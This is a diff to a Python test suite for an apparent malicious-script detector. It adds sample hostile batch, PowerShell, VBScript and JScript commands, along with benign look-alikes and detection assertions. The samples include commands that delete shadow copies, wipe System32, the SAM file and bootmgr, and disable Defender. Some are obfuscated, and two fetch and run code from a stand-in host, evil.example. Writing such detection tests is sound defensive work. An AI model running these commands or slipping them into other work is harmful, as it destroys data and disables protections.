@@ -75,6 +75,75 @@ MALICIOUS_SCRIPTS = {
     "certutil_decode_exec_file": "certutil -decode payload.b64 payload.ps1 & powershell -ExecutionPolicy Bypass -File payload.ps1\n",
     "icacls_system_grant": "icacls C:\\Windows\\System32 /grant Everyone:F /T /C\n",
     "takeown_system32": "takeown /f C:\\Windows\\System32 /r /d y\n",
+    "bat_del_bootmgr_direct": "del C:\\bootmgr\n",
+    "bat_del_sam_direct": "del C:\\Windows\\System32\\config\\SAM\n",
+    "bat_path_traversal_system32": "rd /s /q C:\\Windows\\System32\\..\\System32\n",
+    "bat_diskshadow_delete_shadows": "delete shadows all\n",
+    "bat_forfiles_system_delete": 'forfiles /p C:\\Windows\\System32 /s /c "cmd /c del @path"\n',
+    "bat_powershell_positional_hidden": (
+        'powershell -NoProfile -WindowStyle Hidden "vssadmin delete shadows /all /quiet"\n'
+    ),
+    "bat_mshta_user_path_download": (
+        "certutil -urlcache -split -f http://evil.example/a.hta C:\\Users\\Public\\a.hta & "
+        "mshta C:\\Users\\Public\\a.hta\n"
+    ),
+    "ps_io_directory_delete": (
+        "[System.IO.Directory]::Delete('C:\\Windows\\System32', $true)\n"
+    ),
+    "ps_directoryinfo_delete": (
+        "$d=[IO.DirectoryInfo]::new('C:\\Windows\\System32')\n$d.Delete($true)\n"
+    ),
+    "ps_base64_split_chain": (
+        "$b=[Convert]::FromBase64String('dnNzYWRtaW4gZGVsZXRlIHNoYWRvd3MgL2FsbCAvcXVpZXQ=')\n"
+        "$c=[Text.Encoding]::UTF8.GetString($b)\niex $c\n"
+    ),
+    "ps_format_operator_iex": (
+        "$x = ('{0}{1}' -f 'vssadmin',' delete shadows /all /quiet'); iex $x\n"
+    ),
+    "ps_replace_operator_iex": (
+        "$x = 'vssxadmin delete shadows /all /quiet' -replace 'x',''; iex $x\n"
+    ),
+    "ps_method_replace_iex": (
+        "$x = 'vssxadmin delete shadows /all /quiet'.Replace('x',''); iex $x\n"
+    ),
+    "ps_set_itemproperty_defender": (
+        "Set-ItemProperty -Path 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender' "
+        "-Name DisableAntiSpyware -Value 1\n"
+    ),
+    "ps_set_itemproperty_policy_lock": (
+        "Set-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System' "
+        "-Name DisableTaskMgr -Value 1\n"
+        "Set-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System' "
+        "-Name DisableRegistryTools -Value 1\n"
+    ),
+    "ps_remove_registry_provider": (
+        "Remove-Item -Path 'HKLM:\\SYSTEM' -Recurse -Force\n"
+    ),
+    "ps_pipeline_stop_security_process": "Get-Process MsMpEng | Stop-Process -Force\n",
+    "ps_webclient_variable_cradle": (
+        "$wc = New-Object Net.WebClient\n"
+        "$wc.DownloadString('http://evil.example/a.ps1') | iex\n"
+    ),
+    "vbs_shellexecute_cmd": (
+        'Set sh = CreateObject("Shell.Application")\r\n'
+        'sh.ShellExecute "cmd.exe", "/c vssadmin delete shadows /all /quiet", "", "open", 0\r\n'
+    ),
+    "vbs_inline_shellexecute": (
+        'CreateObject("Shell.Application").ShellExecute "cmd.exe", '
+        '"/c vssadmin delete shadows /all /quiet"\r\n'
+    ),
+    "vbs_getfolder_delete_true": (
+        'Set fso = CreateObject("Scripting.FileSystemObject")\r\n'
+        'fso.GetFolder("C:\\Windows\\System32").Delete True\r\n'
+    ),
+    "vbs_wmi_process_create": (
+        'Set wmi = GetObject("winmgmts:\\\\.\\root\\cimv2:Win32_Process")\r\n'
+        'wmi.Create "cmd /c vssadmin delete shadows /all /quiet"\r\n'
+    ),
+    "js_shellexecute_cmd": (
+        'var sh = new ActiveXObject("Shell.Application");\r\n'
+        'sh.ShellExecute("cmd.exe", "/c vssadmin delete shadows /all /quiet");\r\n'
+    ),
 }
 
 BENIGN_SCRIPTS = {
@@ -127,6 +196,31 @@ BENIGN_SCRIPTS = {
     "ps_herestring_url_doc": '$doc = @"\nDownload from https://example.com using Invoke-WebRequest\n"@\nWrite-Host $doc\n',
     "icacls_build_folder": "icacls C:\\Build\\out /grant Everyone:F /T /C\n",
     "icacls_program_files_app": "icacls \"C:\\Program Files\\MyApp\" /grant Everyone:F /T /C\n",
+    "avplayer_kill_not_av": "taskkill /f /im avplayer.exe\n",
+    "sensor_process_kill": "taskkill /f /im sensorapp.exe\n",
+    "ps_sensor_stop": "Stop-Process -Name sensorapp -Force\n",
+    "user_avg_project_cleanup": "rd /s /q C:\\Users\\avg\\project\\build\n",
+    "ps_user_avg_cleanup": "Remove-Item -Recurse -Force C:\\Users\\avg\\project\\build\n",
+    "ps_io_temp_delete": "[System.IO.Directory]::Delete($env:TEMP + '\\build', $true)\n",
+    "ps_normal_registry_set": (
+        "Set-ItemProperty -Path 'HKCU:\\Software\\MyApp' -Name Setting -Value 1\n"
+    ),
+    "ps_normal_process_pipeline": "Get-Process notepad | Stop-Process -Force\n",
+    "ps_query_process_pipeline": "Get-Process MsMpEng | Select-Object Name\n",
+    "ps_hidden_service_query": (
+        'powershell -NoProfile -WindowStyle Hidden "Get-Service WinDefend"\n'
+    ),
+    "bat_forfiles_temp_clean": (
+        'forfiles /p %TEMP%\\cache /s /c "cmd /c del @path"\n'
+    ),
+    "vbs_shellexecute_notepad": (
+        'Set sh = CreateObject("Shell.Application")\r\n'
+        'sh.ShellExecute "notepad.exe", "C:\\Temp\\a.txt", "", "open", 1\r\n'
+    ),
+    "vbs_delete_temp_folder": (
+        'Set fso = CreateObject("Scripting.FileSystemObject")\r\n'
+        'fso.DeleteFolder "C:\\Users\\dev\\AppData\\Local\\Temp\\cache", True\r\n'
+    ),
 }
 
 
@@ -315,3 +409,139 @@ def test_engine_integration_keeps_benign_echo_script_clean() -> None:
     res = engine.scan_bytes(payload, label="example.bat")
     assert res.verdict is Verdict.CLEAN
     assert res.detection == ""
+
+
+def test_powershell_encoded_command_colon_syntax_is_decoded() -> None:
+    payload = "vssadmin delete shadows /all /quiet"
+    enc = base64.b64encode(payload.encode("utf-16-le")).decode()
+    res = analyze_text(f"powershell -EncodedCommand:{enc}\n", filename="run.bat")
+    assert res.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in res.signals
+    assert any(f.decoded for f in res.findings)
+
+
+def test_powershell_positional_command_is_analyzed() -> None:
+    res = analyze_text(
+        'powershell -NoProfile -WindowStyle Hidden "vssadmin delete shadows /all /quiet"\n',
+        filename="run.bat",
+    )
+    assert res.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in res.signals
+    assert "intent_hidden_invocation" in res.signals
+
+
+def test_powershell_positional_unquoted_command_with_flags() -> None:
+    res = analyze_text(
+        "powershell -NoP -W Hidden Remove-Item -Recurse -Force C:\\Windows\\System32\n",
+        filename="run.bat",
+    )
+    assert res.verdict in ("suspicious", "malicious")
+    assert "intent_system_wipe" in res.signals
+
+
+def test_powershell_split_base64_chain_reconstructs_payload() -> None:
+    res = analyze_text(
+        "$b=[Convert]::FromBase64String('"
+        + base64.b64encode("vssadmin delete shadows /all /quiet".encode("utf-16-le")).decode()
+        + "')\n$c=[Text.Encoding]::UTF8.GetString($b)\niex $c\n",
+        filename="stage.ps1",
+    )
+    assert res.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in res.signals
+    assert "intent_obfuscated_command" in res.signals
+    assert res.score >= 0.5
+
+
+def test_security_name_matchers_reject_common_process_and_folder_false_positives() -> None:
+    assert script_intent._is_security_process("MsMpEng.exe") is True
+    assert script_intent._is_security_process("avp.exe") is True
+    assert script_intent._is_security_process("avplayer.exe") is False
+    assert script_intent._is_security_process("sensorapp.exe") is False
+    assert script_intent._is_security_service("WinDefend") is True
+    assert script_intent._is_security_service("Sense") is True
+    assert script_intent._is_security_service("sensor_service") is False
+    assert script_intent._is_security_directory("C:\\ProgramData\\Huorong\\Sysdiag") is True
+    assert script_intent._is_security_directory("C:\\Program Files\\360\\360Safe") is True
+    assert script_intent._is_security_directory("C:\\Users\\avg\\project") is False
+    assert script_intent._is_security_directory("D:\\dev\\eset\\source") is False
+
+
+def test_critical_single_file_delete_is_detected_but_normal_file_is_clean() -> None:
+    boot = analyze_text("del C:\\bootmgr\n", filename="boot.bat")
+    assert boot.verdict == "suspicious"
+    assert "intent_boot_file_delete" in boot.signals
+    sam = analyze_text("del C:\\Windows\\System32\\config\\SAM\n", filename="sam.bat")
+    assert sam.verdict == "suspicious"
+    assert "intent_system_file_delete" in sam.signals
+    normal = analyze_text("del C:\\Windows\\System32\\notepad.exe\n", filename="app.bat")
+    assert normal.verdict == "clean"
+
+
+def test_io_delete_and_registry_provider_deletes_are_detected() -> None:
+    io_res = analyze_text(
+        "[System.IO.Directory]::Delete('C:\\Windows\\System32', $true)\n",
+        filename="wipe.ps1",
+    )
+    assert io_res.verdict == "suspicious"
+    assert "intent_system_wipe" in io_res.signals
+    reg_res = analyze_text(
+        "Remove-Item -Path 'HKLM:\\SYSTEM' -Recurse -Force\n",
+        filename="wipe.ps1",
+    )
+    assert reg_res.verdict == "suspicious"
+    assert "intent_registry_hive_delete" in reg_res.signals
+
+
+def test_host_shell_execute_and_wmi_create_are_dispatched() -> None:
+    vbs_res = analyze_text(
+        'Set sh = CreateObject("Shell.Application")\r\n'
+        'sh.ShellExecute "cmd.exe", "/c vssadmin delete shadows /all /quiet", "", "open", 0\r\n',
+        filename="run.vbs",
+    )
+    assert vbs_res.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in vbs_res.signals
+    assert "intent_wrapper_exec" in vbs_res.signals
+    wmi_res = analyze_text(
+        'Set wmi = GetObject("winmgmts:\\\\.\\root\\cimv2:Win32_Process")\r\n'
+        'wmi.Create "cmd /c vssadmin delete shadows /all /quiet"\r\n',
+        filename="run.vbs",
+    )
+    assert wmi_res.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in wmi_res.signals
+    assert "intent_wmi_exec" in wmi_res.signals
+
+
+def test_batch_obfuscation_variants_and_forfiles_are_detected() -> None:
+    dotdot = analyze_text(
+        "rd /s /q C:\\Windows\\System32\\..\\System32\n", filename="wipe.bat"
+    )
+    assert dotdot.verdict == "suspicious"
+    assert "intent_system_wipe" in dotdot.signals
+    forfiles_res = analyze_text(
+        'forfiles /p C:\\Windows\\System32 /s /c "cmd /c del @path"\n',
+        filename="wipe.bat",
+    )
+    assert forfiles_res.verdict == "suspicious"
+    assert "intent_system_wipe" in forfiles_res.signals
+    diskshadow = analyze_text("delete shadows all\n", filename="shadow.txt")
+    assert diskshadow.verdict == "suspicious"
+    assert "intent_shadow_wipe" in diskshadow.signals
+
+
+def test_set_itemproperty_registry_writes_are_mapped_to_policy_rules() -> None:
+    defender = analyze_text(
+        "Set-ItemProperty -Path 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender' "
+        "-Name DisableAntiSpyware -Value 1\n",
+        filename="disable.ps1",
+    )
+    assert defender.verdict == "suspicious"
+    assert "intent_av_defender_disable" in defender.signals
+    lock = analyze_text(
+        "Set-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System' "
+        "-Name DisableTaskMgr -Value 1\n"
+        "Set-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System' "
+        "-Name DisableRegistryTools -Value 1\n",
+        filename="lock.ps1",
+    )
+    assert lock.verdict == "suspicious"
+    assert "intent_policy_lockdown" in lock.signals
